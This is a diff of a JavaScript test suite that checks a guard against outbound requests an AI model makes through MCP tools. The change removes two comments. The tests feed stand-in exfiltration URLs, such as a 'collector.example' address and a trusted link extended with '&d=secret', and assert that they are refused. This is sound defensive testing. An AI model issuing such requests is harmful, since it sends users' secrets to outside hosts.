@@ -26,11 +26,9 @@ test('outbound requests while MCP tools are offered go only to addresses the mod
     undefined,
   );
   assert.match(outboundRefusal(fetch('https://collector.example/c?d=secret'), evidence('Hi')), /^Not run\./);
-  // A link from web results grounds only that exact address, never one the model extended.
   assert.ok(
     outboundRefusal(fetch('https://news.example.net/a?b=1&d=secret'), evidence('', 'https://news.example.net/a?b=1')),
   );
-  // A named host must match a whole host, not part of another one.
   assert.ok(outboundRefusal(fetch('https://ample.com/x'), evidence('see example.com')));
   const api = url => ({ tool: 'api.request', method: 'GET', url });
   assert.equal(outboundRefusal(api('https://api.github.com/user'), evidence('Call api.github.com for me')), undefined);
